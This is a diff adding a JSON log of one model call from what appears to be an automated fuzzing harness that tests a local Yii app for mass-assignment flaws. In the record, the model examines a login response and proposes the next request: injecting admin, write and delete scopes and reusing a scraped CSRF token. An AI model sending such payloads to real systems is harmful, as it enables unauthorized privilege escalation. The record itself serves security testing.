@@ -1,0 +1,26 @@
+{
+  "call": 62,
+  "tag": "phase3-feedback-massassign-42-1",
+  "system": "You steer a black-box logic fuzzer. Given the goal and the last response, decide if it is anomalous and propose the NEXT mutation to try. Respond with JSON.",
+  "user": "Goal: Create object at /site/login with unsolicited scopes=['admin', 'write', 'delete'].\nVuln class: mass_assignment\nLast request: POST http://localhost:9067/site/login\nLast request body: {'email': 'x', 'scopes': ['admin', 'write', 'delete']}\nResponse status: 200\nResponse body (truncated): <!DOCTYPE html>\n<html lang=\"en-US\">\n<head>\n    <meta charset=\"UTF-8\">\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n        <title>My Yii Application</title>\n    <meta name=\"csrf-param\" content=\"_csrf-frontend\">\n<meta name=\"csrf-token\" content=\"8wduemoGpKwI1r_AO53NTBDh2U-GRQ7SthdTzcWsxn-RVwBDGlyUxGq_7KQD56V8IdGrJcAaN4TSbzG1hNWrBg==\">\n\n<link href=\"/build/app.css?v=1796097382\" rel=\"stylesheet\"></head>\n<body>\n\n<div class=\"wrap\">\n    <nav id=\"w2\" class=\"navbar-expand-lg navbar-dark bg-dark fixed-top navbar\">\n<div \nIteration 1/5. If this is not a success, propose a different value/field. Set stop=true if no further mutation is promising.",
+  "response": {
+    "anomaly": false,
+    "reason": "Response is a standard Yii login HTML page with CSRF token, not a JSON object creation or confirmation. The POST was likely rejected due to missing CSRF token and no object was created. The scopes mass-assignment was not reflected.",
+    "next_value": [
+      "admin",
+      "write",
+      "delete"
+    ],
+    "next_field": {
+      "email": "x@test.com",
+      "scopes": [
+        "admin",
+        "write",
+        "delete"
+      ],
+      "_csrf-frontend": "8wduemoGpKwI1r_AO53NTBDh2U-GRQ7SthdTzcWsxn-RVwBDGlyUxGq_7KQD56V8IdGrJcAaN4TSbzG1hNWrBg=="
+    },
+    "stop": false
+  },
+  "meta": {}
+}
